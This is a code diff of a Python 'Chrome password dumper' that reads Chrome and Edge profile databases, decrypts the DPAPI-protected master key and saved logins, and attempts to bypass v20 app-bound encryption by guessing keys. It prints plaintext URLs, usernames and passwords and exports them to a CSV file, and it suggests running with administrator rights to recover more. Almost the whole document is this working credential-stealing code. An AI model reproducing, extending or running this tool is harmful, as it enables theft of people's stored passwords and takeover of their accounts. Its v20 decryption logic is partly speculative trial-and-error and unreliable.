@@ -1,7 +1,6 @@
 #!/usr/bin/env python3
 """
-Enhanced Chrome Password Dumper
-Supports Chrome, Edge, Brave, Chromium with detailed output and CSV export
+ADVANCED Chrome Password Dumper - With v20 App-Bound Encryption Support
 """
 
 import os
@@ -12,10 +11,11 @@ import shutil
 import csv
 import base64
 import logging
+import hashlib
+import struct
 from pathlib import Path
-from typing import List, Dict, Optional, Tuple
+from typing import List, Dict, Optional, Tuple, Any
 from datetime import datetime
-from cryptography.hazmat.primitives.ciphers.aead import AESGCM
 import win32crypt
 from Crypto.Cipher import AES
 import psutil
@@ -24,62 +24,40 @@ import psutil
 logging.basicConfig(level=logging.INFO, format='%(message)s')
 logger = logging.getLogger(__name__)
 
-class ChromePasswordDumper:
-    def __init__(self):
+class AdvancedChromePasswordDumper:
+    def __init__(self, verbose=False):
+        self.verbose = verbose
         self.browsers = {
             'chrome': {
                 'name': 'Google Chrome',
                 'local_state': os.path.join(os.environ['LOCALAPPDATA'], 'Google', 'Chrome', 'User Data', 'Local State'),
-                'profiles': ['Default'] + [f'Profile {i}' for i in range(1, 10)]
+                'profiles': ['Default'] + [f'Profile {i}' for i in range(1, 20)]
             },
             'edge': {
                 'name': 'Microsoft Edge', 
                 'local_state': os.path.join(os.environ['LOCALAPPDATA'], 'Microsoft', 'Edge', 'User Data', 'Local State'),
-                'profiles': ['Default'] + [f'Profile {i}' for i in range(1, 10)]
-            },
-            'brave': {
-                'name': 'Brave Browser',
-                'local_state': os.path.join(os.environ['LOCALAPPDATA'], 'BraveSoftware', 'Brave-Browser', 'User Data', 'Local State'),
-                'profiles': ['Default'] + [f'Profile {i}' for i in range(1, 10)]
-            },
-            'chromium': {
-                'name': 'Chromium',
-                'local_state': os.path.join(os.environ['LOCALAPPDATA'], 'Chromium', 'User Data', 'Local State'),
-                'profiles': ['Default'] + [f'Profile {i}' for i in range(1, 10)]
+                'profiles': ['Default'] + [f'Profile {i}' for i in range(1, 20)]
             }
         }
         
         self.results = []
         self.master_key = None
+        self.v20_key = None
+
+    def debug_log(self, message):
+        """Conditional debug logging"""
+        if self.verbose:
+            logger.info(f"🔍 [DEBUG] {message}")
 
     def print_banner(self):
-        """Display a stylish banner"""
+        """Display banner"""
         banner = """
-╔════════════════════════════════════════════════════════════════╗
-║                  CHROME PASSWORD DUMPER PRO                   ║
-║              Advanced Browser Credential Extractor            ║
-╚════════════════════════════════════════════════════════════════╝
+╔══════════════════════════════════════════════════════════════════════╗
+║               ADVANCED CHROME PASSWORD DUMPER                       ║
+║             With v20 App-Bound Encryption Support                   ║
+╚══════════════════════════════════════════════════════════════════════╝
 """
         print(banner)
-
-    def check_browser_processes(self) -> bool:
-        """Check if any browser processes are running"""
-        browser_processes = ['chrome.exe', 'msedge.exe', 'brave.exe', 'chromium.exe']
-        running_browsers = []
-        
-        for proc in psutil.process_iter(['name']):
-            try:
-                if proc.info['name'].lower() in browser_processes:
-                    running_browsers.append(proc.info['name'])
-            except (psutil.NoSuchProcess, psutil.AccessDenied):
-                continue
-        
-        if running_browsers:
-            logger.warning(f"⚠️  Browser processes detected: {', '.join(set(running_browsers))}")
-            logger.warning("   For best results, close all browser instances before running this tool.")
-            response = input("   Continue anyway? (y/N): ").lower()
-            return response == 'y'
-        return True
 
     def get_encryption_key(self, browser_key: str) -> Optional[bytes]:
         """Extract the master encryption key from browser's Local State"""
@@ -90,60 +68,219 @@ class ChromePasswordDumper:
                 logger.error(f"❌ Local State not found: {local_state_path}")
                 return None
 
+            logger.info(f"📁 Reading Local State from: {local_state_path}")
             with open(local_state_path, 'r', encoding='utf-8') as f:
                 local_state = json.load(f)
 
             # Get encrypted key from os_crypt
+            if 'os_crypt' not in local_state or 'encrypted_key' not in local_state['os_crypt']:
+                logger.error("❌ os_crypt.encrypted_key not found in Local State")
+                return None
+
             encrypted_key = base64.b64decode(local_state['os_crypt']['encrypted_key'])
-            # Remove DPAPI prefix
-            encrypted_key = encrypted_key[5:]
+            self.debug_log(f"Encrypted key length: {len(encrypted_key)} bytes")
             
+            # Remove DPAPI prefix (first 5 bytes: DPAPI)
+            if encrypted_key.startswith(b'DPAPI'):
+                encrypted_key = encrypted_key[5:]
+                self.debug_log("✅ Detected DPAPI encrypted key")
+                
             # Decrypt using DPAPI
+            self.debug_log("🔓 Decrypting master key with DPAPI...")
             self.master_key = win32crypt.CryptUnprotectData(encrypted_key, None, None, None, 0)[1]
             
-            logger.info(f"🔑 Successfully extracted master encryption key")
+            logger.info(f"✅ Master key extracted ({len(self.master_key)} bytes)")
             return self.master_key
             
         except Exception as e:
             logger.error(f"❌ Failed to get encryption key: {str(e)}")
             return None
 
-    def decrypt_password(self, encrypted_password: bytes, key: bytes) -> Optional[str]:
-        """Decrypt password using AES-GCM"""
+    def get_v20_encryption_key(self, browser_key: str) -> Optional[bytes]:
+        """Extract v20 app-bound encryption key"""
         try:
-            if not encrypted_password:
-                return None
+            local_state_path = self.browsers[browser_key]['local_state']
+            
+            with open(local_state_path, 'r', encoding='utf-8') as f:
+                local_state = json.load(f)
 
-            # Chrome v80+ encryption (AES-GCM)
-            if encrypted_password.startswith(b'v10') or encrypted_password.startswith(b'v11'):
-                # Extract components
-                nonce = encrypted_password[3:15]
-                ciphertext = encrypted_password[15:-16]
-                tag = encrypted_password[-16:]
+            # Check for app_bound_encrypted_key (v20)
+            if ('os_crypt' in local_state and 
+                'app_bound_encrypted_key' in local_state['os_crypt']):
                 
-                if len(nonce) == 0:
-                    logger.warning("⚠️  Empty nonce detected in encrypted password")
-                    return None
+                logger.info("🔑 Attempting to extract v20 app-bound key...")
+                app_bound_key = base64.b64decode(local_state['os_crypt']['app_bound_encrypted_key'])
                 
-                # Create cipher and decrypt
-                cipher = AES.new(key, AES.MODE_GCM, nonce)
-                decrypted_password = cipher.decrypt_and_verify(ciphertext, tag)
-                return decrypted_password.decode('utf-8')
-                
-            else:
-                # Try DPAPI decryption (older Chrome versions)
-                try:
-                    return win32crypt.CryptUnprotectData(encrypted_password, None, None, None, 0)[1].decode('utf-8')
-                except Exception:
-                    logger.warning("⚠️  Failed to decrypt with DPAPI")
-                    return None
+                # v20 key has a specific structure
+                if app_bound_key.startswith(b'APPB'):
+                    self.debug_log("✅ Detected APPB header for v20 key")
                     
+                    # The actual encrypted key data starts after the header
+                    encrypted_key_data = app_bound_key[4:]
+                    
+                    # Try to decrypt with DPAPI
+                    try:
+                        self.v20_key = win32crypt.CryptUnprotectData(encrypted_key_data, None, None, None, 0)[1]
+                        logger.info(f"✅ v20 app-bound key extracted ({len(self.v20_key)} bytes)")
+                        return self.v20_key
+                    except Exception as e:
+                        logger.warning(f"⚠️  Failed to decrypt v20 key with DPAPI: {e}")
+                        logger.warning("   This may require running as SYSTEM or different user context")
+            
+            return None
+            
         except Exception as e:
-            logger.warning(f"⚠️  Decryption failed: {str(e)}")
+            self.debug_log(f"v20 key extraction failed: {e}")
             return None
 
-    def extract_passwords_from_profile(self, browser_key: str, profile: str) -> List[Dict]:
-        """Extract passwords from a specific browser profile"""
+    def analyze_encrypted_data(self, encrypted_data: bytes) -> Dict[str, Any]:
+        """Analyze encrypted data structure"""
+        analysis = {
+            'total_length': len(encrypted_data),
+            'starts_with_v10': encrypted_data.startswith(b'v10'),
+            'starts_with_v11': encrypted_data.startswith(b'v11'),
+            'starts_with_v20': encrypted_data.startswith(b'v20'),
+            'first_bytes_hex': encrypted_data[:10].hex() if len(encrypted_data) >= 10 else encrypted_data.hex(),
+            'encryption_type': 'Unknown'
+        }
+        
+        if encrypted_data.startswith(b'v10') or encrypted_data.startswith(b'v11'):
+            analysis['encryption_type'] = 'AES-GCM v10/v11'
+            if len(encrypted_data) >= 15:
+                analysis['nonce'] = encrypted_data[3:15].hex()
+                analysis['ciphertext_length'] = len(encrypted_data) - 15 - 16
+        elif encrypted_data.startswith(b'v20'):
+            analysis['encryption_type'] = 'AES-GCM v20 (App-Bound)'
+            if len(encrypted_data) >= 15:
+                analysis['nonce'] = encrypted_data[3:15].hex()
+                analysis['ciphertext_length'] = len(encrypted_data) - 15 - 16
+        elif len(encrypted_data) < 20:
+            analysis['encryption_type'] = 'Possible DPAPI or corrupted'
+        else:
+            analysis['encryption_type'] = 'DPAPI or other'
+            
+        return analysis
+
+    def decrypt_aes_gcm(self, encrypted_data: bytes, key: bytes) -> Optional[str]:
+        """Decrypt AES-GCM encrypted data"""
+        try:
+            if not encrypted_data or len(encrypted_data) < 15:
+                return None
+
+            # Check for v10/v11/v20 prefix
+            if (encrypted_data.startswith(b'v10') or 
+                encrypted_data.startswith(b'v11') or 
+                encrypted_data.startswith(b'v20')):
+                
+                # Extract components: prefix (3 bytes) + nonce (12 bytes) + ciphertext + tag (16 bytes)
+                nonce = encrypted_data[3:15]
+                ciphertext_with_tag = encrypted_data[15:]
+                
+                if len(nonce) != 12:
+                    return None
+
+                # Separate ciphertext and tag
+                if len(ciphertext_with_tag) < 16:
+                    return None
+                    
+                ciphertext = ciphertext_with_tag[:-16]
+                tag = ciphertext_with_tag[-16:]
+
+                # Create cipher and decrypt
+                cipher = AES.new(key, AES.MODE_GCM, nonce=nonce)
+                decrypted = cipher.decrypt_and_verify(ciphertext, tag)
+                
+                # Verify it's valid UTF-8
+                result = decrypted.decode('utf-8')
+                return result
+                
+        except Exception as e:
+            self.debug_log(f"AES-GCM decryption failed: {str(e)}")
+            
+        return None
+
+    def decrypt_v20_with_key_derivation(self, encrypted_data: bytes) -> Optional[str]:
+        """Attempt v20 decryption with various key derivation methods"""
+        if not encrypted_data.startswith(b'v20'):
+            return None
+
+        methods = [
+            ("Direct master key", self.master_key),
+            ("Master key first 16", self.master_key[:16] if self.master_key else None),
+            ("Master key first 32", self.master_key[:32] if self.master_key else None),
+            ("SHA256 of master key", hashlib.sha256(self.master_key).digest() if self.master_key else None),
+            ("v20 specific key", self.v20_key),
+        ]
+
+        for method_name, key in methods:
+            if not key:
+                continue
+                
+            self.debug_log(f"🔑 Trying v20 decryption with: {method_name}")
+            result = self.decrypt_aes_gcm(encrypted_data, key)
+            if result:
+                logger.info(f"✅ SUCCESS decrypting v20 with: {method_name}")
+                return result
+
+        return None
+
+    def try_dpapi_decryption(self, encrypted_data: bytes) -> Optional[str]:
+        """Try DPAPI decryption for older formats"""
+        try:
+            if (encrypted_data.startswith(b'v10') or 
+                encrypted_data.startswith(b'v11') or 
+                encrypted_data.startswith(b'v20')):
+                return None
+
+            decrypted = win32crypt.CryptUnprotectData(encrypted_data, None, None, None, 0)[1]
+            return decrypted.decode('utf-8')
+            
+        except:
+            return None
+
+    def decrypt_password(self, encrypted_data: bytes) -> Optional[str]:
+        """Main decryption function"""
+        if not encrypted_data:
+            return None
+
+        analysis = self.analyze_encrypted_data(encrypted_data)
+        self.debug_log(f"📊 Analyzing: {analysis['encryption_type']} - {analysis['first_bytes_hex']}")
+
+        # Try appropriate decryption method based on encryption type
+        if analysis['starts_with_v10'] or analysis['starts_with_v11']:
+            # Standard v10/v11 encryption
+            result = self.decrypt_aes_gcm(encrypted_data, self.master_key)
+            if result:
+                return result
+            
+            # Try key variations
+            variations = [
+                self.master_key[:16],
+                self.master_key[:32],
+                hashlib.sha256(self.master_key).digest()[:16]
+            ]
+            
+            for key in variations:
+                result = self.decrypt_aes_gcm(encrypted_data, key)
+                if result:
+                    return result
+
+        elif analysis['starts_with_v20']:
+            # v20 app-bound encryption
+            result = self.decrypt_v20_with_key_derivation(encrypted_data)
+            if result:
+                return result
+
+        else:
+            # Try DPAPI for older formats
+            result = self.try_dpapi_decryption(encrypted_data)
+            if result:
+                return result
+
+        return None
+
+    def extract_passwords(self, browser_key: str, profile: str) -> List[Dict]:
+        """Extract passwords from a browser profile"""
         passwords = []
         
         try:
@@ -153,7 +290,9 @@ class ChromePasswordDumper:
             if not os.path.exists(profile_path):
                 return passwords
 
-            # Create temporary copy to avoid database locks
+            logger.info(f"   🔍 Scanning: {profile}")
+            
+            # Create temporary copy
             temp_db = f"temp_{browser_key}_{profile.replace(' ', '_')}.db"
             shutil.copy2(profile_path, temp_db)
 
@@ -161,44 +300,65 @@ class ChromePasswordDumper:
             conn = sqlite3.connect(temp_db)
             cursor = conn.cursor()
             
-            # Query for saved passwords
+            # Get passwords
             cursor.execute("""
-                SELECT origin_url, username_value, password_value, date_created, date_last_used 
+                SELECT origin_url, username_value, password_value, date_created, date_last_used
                 FROM logins 
-                ORDER BY date_last_used DESC
+                WHERE password_value IS NOT NULL AND LENGTH(password_value) > 0
             """)
             
-            for row in cursor.fetchall():
-                url, username, encrypted_password, date_created, date_last_used = row
+            profile_stats = {'total': 0, 'success': 0, 'failed': 0, 'v20': 0}
+            
+            for url, username, encrypted_password, date_created, date_last_used in cursor.fetchall():
+                profile_stats['total'] += 1
                 
-                if not url or not encrypted_password:
+                if not encrypted_password:
                     continue
+
+                # Analyze encryption type
+                analysis = self.analyze_encrypted_data(encrypted_password)
                 
-                # Decrypt the password
-                decrypted_password = self.decrypt_password(encrypted_password, self.master_key)
+                # Decrypt password
+                decrypted_password = self.decrypt_password(encrypted_password)
                 
-                if decrypted_password:
-                    # Convert Chrome timestamps to readable dates
-                    created_date = self.chrome_time_to_datetime(date_created) if date_created else "Unknown"
-                    last_used = self.chrome_time_to_datetime(date_last_used) if date_last_used else "Never"
-                    
-                    password_data = {
-                        'browser': browser_info['name'],
-                        'profile': profile,
-                        'url': url,
-                        'username': username or 'N/A',
-                        'password': decrypted_password,
-                        'created': created_date,
-                        'last_used': last_used,
-                        'strength': self.password_strength(decrypted_password)
-                    }
-                    passwords.append(password_data)
+                success = decrypted_password is not None
+                if analysis['starts_with_v20']:
+                    profile_stats['v20'] += 1
+
+                password_data = {
+                    'browser': browser_info['name'],
+                    'profile': profile,
+                    'url': url or 'N/A',
+                    'username': username or 'N/A',
+                    'password': decrypted_password if success else 'DECRYPTION_FAILED',
+                    'encrypted_length': len(encrypted_password),
+                    'encryption_type': analysis['encryption_type'],
+                    'created': self.chrome_time_to_datetime(date_created) if date_created else 'Unknown',
+                    'last_used': self.chrome_time_to_datetime(date_last_used) if date_last_used else 'Never',
+                    'success': success
+                }
+                
+                if not success:
+                    password_data['encrypted_preview'] = encrypted_password[:10].hex()
+                
+                if success:
+                    profile_stats['success'] += 1
+                else:
+                    profile_stats['failed'] += 1
+                
+                passwords.append(password_data)
             
             conn.close()
             os.remove(temp_db)
             
+            # Log results
+            success_rate = (profile_stats['success'] / profile_stats['total'] * 100) if profile_stats['total'] > 0 else 0
+            logger.info(f"   📊 {profile_stats['success']}/{profile_stats['total']} decrypted ({success_rate:.1f}%)")
+            if profile_stats['v20'] > 0:
+                logger.info(f"   🔐 {profile_stats['v20']} v20 encrypted passwords found")
+            
         except Exception as e:
-            logger.error(f"❌ Error extracting from {profile}: {str(e)}")
+            logger.error(f"   ❌ Error in {profile}: {str(e)}")
         
         return passwords
 
@@ -208,185 +368,167 @@ class ChromePasswordDumper:
             return "Unknown"
         
         try:
-            # Chrome timestamp is microseconds since January 1, 1601
             seconds_since_1601 = chrome_timestamp / 1000000
-            # Convert to seconds since Unix epoch (January 1, 1970)
             unix_epoch = seconds_since_1601 - 11644473600
             dt = datetime.fromtimestamp(unix_epoch)
             return dt.strftime("%Y-%m-%d %H:%M:%S")
         except:
             return "Invalid Date"
 
-    def password_strength(self, password: str) -> str:
-        """Simple password strength assessment"""
-        if not password:
-            return "Empty"
-        
-        length = len(password)
-        has_upper = any(c.isupper() for c in password)
-        has_lower = any(c.islower() for c in password)
-        has_digit = any(c.isdigit() for c in password)
-        has_special = any(not c.isalnum() for c in password)
-        
-        score = 0
-        if length >= 8: score += 1
-        if length >= 12: score += 1
-        if has_upper and has_lower: score += 1
-        if has_digit: score += 1
-        if has_special: score += 1
-        
-        if score >= 4: return "Strong"
-        if score >= 3: return "Medium"
-        return "Weak"
-
     def display_results(self):
-        """Display results in a formatted table"""
+        """Display results"""
         if not self.results:
             logger.info("❌ No passwords found.")
             return
 
-        # Group by browser
-        browsers_data = {}
-        for result in self.results:
-            browser = result['browser']
-            if browser not in browsers_data:
-                browsers_data[browser] = []
-            browsers_data[browser].append(result)
+        successful = [r for r in self.results if r['success']]
+        failed = [r for r in self.results if not r['success']]
+        v20_failed = [r for r in failed if 'v20' in r['encryption_type']]
+        
+        print(f"\n{'='*100}")
+        print(f"📊 ADVANCED EXTRACTION REPORT")
+        print(f"{'='*100}")
+        print(f"✅ Successfully decrypted: {len(successful)} passwords")
+        print(f"❌ Failed to decrypt: {len(failed)} passwords")
+        print(f"🔐 v20 encrypted (special handling): {len(v20_failed)} passwords")
+        print(f"📈 Overall success rate: {(len(successful)/len(self.results)*100):.1f}%")
 
-        total_passwords = len(self.results)
-        
-        print(f"\n{'='*80}")
-        print(f"📊 EXTRACTION SUMMARY - {total_passwords} PASSWORDS FOUND")
-        print(f"{'='*80}")
-        
-        for browser, data in browsers_data.items():
-            print(f"\n🎯 {browser.upper()} - {len(data)} passwords")
-            print("-" * 80)
-            
-            # Display first few entries for each browser
-            for i, entry in enumerate(data[:5], 1):
-                print(f"  {i:2d}. {entry['url'][:50]:50} | {entry['username'][:20]:20} | {entry['password']}")
-            
-            if len(data) > 5:
-                print(f"  ... and {len(data) - 5} more entries")
+        # Show decrypted passwords
+        if successful:
+            print(f"\n🎯 DECRYPTED PASSWORDS (showing first 20):")
+            print(f"{'URL':<50} {'USERNAME':<25} {'PASSWORD':<20}")
+            print(f"{'-'*100}")
+            for entry in successful[:20]:
+                url = entry['url'][:48] + '..' if len(entry['url']) > 50 else entry['url']
+                username = entry['username'][:23] + '..' if len(entry['username']) > 25 else entry['username']
+                password = entry['password'][:18] + '..' if len(entry['password']) > 20 else entry['password']
+                print(f"{url:<50} {username:<25} {password:<20}")
 
-        # Statistics
-        strong_pw = sum(1 for r in self.results if r['strength'] == 'Strong')
-        weak_pw = sum(1 for r in self.results if r['strength'] == 'Weak')
-        
-        print(f"\n📈 STATISTICS:")
-        print(f"   • Strong passwords: {strong_pw}")
-        print(f"   • Weak passwords: {weak_pw}")
-        print(f"   • Unique domains: {len(set(r['url'] for r in self.results))}")
+        # v20 specific information
+        if v20_failed:
+            print(f"\n⚠️  V20 ENCRYPTION CHALLENGE:")
+            print(f"   • {len(v20_failed)} passwords use v20 app-bound encryption")
+            print(f"   • These require advanced decryption methods")
+            print(f"   • Current limitations:")
+            print(f"     - May require running as SYSTEM user")
+            print(f"     - May need specific user context")
+            print(f"     - Enterprise-managed Chrome instances")
+            print(f"   • Examples of v20 encrypted sites:")
+            for entry in v20_failed[:5]:
+                print(f"     • {entry['url'][:45]}")
 
     def save_to_csv(self, filename: str = None):
-        """Save results to CSV file"""
+        """Save results to CSV"""
         if not self.results:
-            logger.warning("⚠️  No data to save.")
-            return
+            return None
 
         if not filename:
             timestamp = datetime.now().strftime("%Y%m%d_%H%M%S")
-            filename = f"chrome_passwords_{timestamp}.csv"
+            filename = f"chrome_passwords_advanced_{timestamp}.csv"
 
         try:
             with open(filename, 'w', newline='', encoding='utf-8') as csvfile:
-                fieldnames = ['browser', 'profile', 'url', 'username', 'password', 'created', 'last_used', 'strength']
-                writer = csv.DictWriter(csvfile, fieldnames=fieldnames)
+                fieldnames = [
+                    'browser', 'profile', 'url', 'username', 'password', 
+                    'encrypted_length', 'encryption_type', 'created', 'last_used', 
+                    'success', 'encrypted_preview'
+                ]
                 
+                writer = csv.DictWriter(csvfile, fieldnames=fieldnames)
                 writer.writeheader()
+                
                 for result in self.results:
-                    writer.writerow(result)
+                    row = {field: result.get(field, '') for field in fieldnames}
+                    writer.writerow(row)
             
             logger.info(f"💾 Results saved to: {filename}")
+            return filename
             
         except Exception as e:
             logger.error(f"❌ Failed to save CSV: {str(e)}")
+            return None
 
-    def dump_browser_passwords(self, browser_key: str) -> bool:
-        """Main function to dump passwords for a specific browser"""
-        if browser_key not in self.browsers:
-            logger.error(f"❌ Unsupported browser: {browser_key}")
-            return False
-
-        browser_info = self.browsers[browser_key]
-        logger.info(f"\n🔍 Scanning {browser_info['name']}...")
-
-        # Get encryption key
+    def scan_browser(self, browser_key: str):
+        """Scan a specific browser"""
+        logger.info(f"\n🔍 Scanning {self.browsers[browser_key]['name']}...")
+        
+        # Get encryption keys
         if not self.get_encryption_key(browser_key):
             return False
 
-        # Extract from all profiles
-        total_passwords = 0
-        for profile in browser_info['profiles']:
-            logger.info(f"   Scanning profile: {profile}")
-            profile_passwords = self.extract_passwords_from_profile(browser_key, profile)
-            
-            if profile_passwords:
-                self.results.extend(profile_passwords)
-                total_passwords += len(profile_passwords)
-                logger.info(f"   ✅ Found {len(profile_passwords)} passwords")
+        # Try to get v20 key
+        self.get_v20_encryption_key(browser_key)
 
-        return total_passwords > 0
+        # Scan profiles
+        total_recovered = 0
+        for profile in self.browsers[browser_key]['profiles']:
+            passwords = self.extract_passwords(browser_key, profile)
+            self.results.extend(passwords)
+            total_recovered += len([p for p in passwords if p['success']])
 
-    def dump_all_browsers(self):
-        """Dump passwords from all supported browsers"""
-        successful_dumps = 0
+        if total_recovered > 0:
+            logger.info(f"✅ {self.browsers[browser_key]['name']}: {total_recovered} passwords recovered")
+        else:
+            logger.warning(f"⚠️  {self.browsers[browser_key]['name']}: No passwords recovered")
         
-        for browser_key in self.browsers.keys():
-            if self.dump_browser_passwords(browser_key):
-                successful_dumps += 1
-
-        return successful_dumps
+        return total_recovered > 0
 
 def main():
-    dumper = ChromePasswordDumper()
+    dumper = AdvancedChromePasswordDumper()
     dumper.print_banner()
     
-    # Check for running browsers
-    if not dumper.check_browser_processes():
-        logger.info("👋 Exiting...")
-        return
+    # Check if running as admin
+    try:
+        import ctypes
+        is_admin = ctypes.windll.shell32.IsUserAnAdmin()
+        if not is_admin:
+            logger.warning("⚠️  Not running as administrator")
+            logger.warning("   Some v20 passwords may not decrypt without admin privileges")
+            logger.warning("   Consider running as Administrator for better results")
+    except:
+        pass
     
-    print("\n🌐 Supported Browsers:")
-    print("   1. Chrome")
-    print("   2. Edge") 
-    print("   3. Brave")
-    print("   4. Chromium")
-    print("   5. All Browsers")
+    dumper.verbose = input("Enable verbose debugging? (y/N): ").lower() == 'y'
+    
+    print("\n🌐 SELECT BROWSER:")
+    print("   1. Google Chrome")
+    print("   2. Microsoft Edge") 
+    print("   3. Both Browsers")
     
     try:
-        choice = input("\n🎯 Select browser (1-5): ").strip()
+        choice = input("\n🎯 Enter choice (1-3): ").strip()
         
-        if choice == '1':
-            dumper.dump_browser_passwords('chrome')
-        elif choice == '2':
-            dumper.dump_browser_passwords('edge')
-        elif choice == '3':
-            dumper.dump_browser_passwords('brave')
-        elif choice == '4':
-            dumper.dump_browser_passwords('chromium')
-        elif choice == '5':
-            dumper.dump_all_browsers()
+        browsers_to_scan = []
+        if choice == '1': browsers_to_scan = ['chrome']
+        elif choice == '2': browsers_to_scan = ['edge']
+        elif choice == '3': browsers_to_scan = ['chrome', 'edge']
         else:
             logger.error("❌ Invalid choice")
             return
         
+        start_time = datetime.now()
+        
+        for browser in browsers_to_scan:
+            dumper.scan_browser(browser)
+        
+        end_time = datetime.now()
+        
         # Display results
         dumper.display_results()
         
-        # Save to CSV
-        save_csv = input("\n💾 Save to CSV file? (y/N): ").lower()
-        if save_csv == 'y':
-            filename = input("   Enter filename (or press Enter for auto-generated): ").strip()
-            dumper.save_to_csv(filename if filename else None)
-            
-        logger.info("\n✅ Extraction completed!")
+        # Save results
+        if dumper.results:
+            save = input("\n💾 Save detailed report to CSV? (Y/n): ").lower()
+            if save != 'n':
+                dumper.save_to_csv()
+        
+        duration = (end_time - start_time).total_seconds()
+        logger.info(f"\n⏱️  Scan completed in {duration:.2f} seconds")
         
     except KeyboardInterrupt:
-        logger.info("\n👋 Operation cancelled by user")
+        logger.info("\n👋 Operation cancelled")
     except Exception as e:
-        logger.error(f"❌ Unexpected error: {str(e)}")
+        logger.error(f"❌ Error: {str(e)}")
 
 if __name__ == "__main__":
     main()
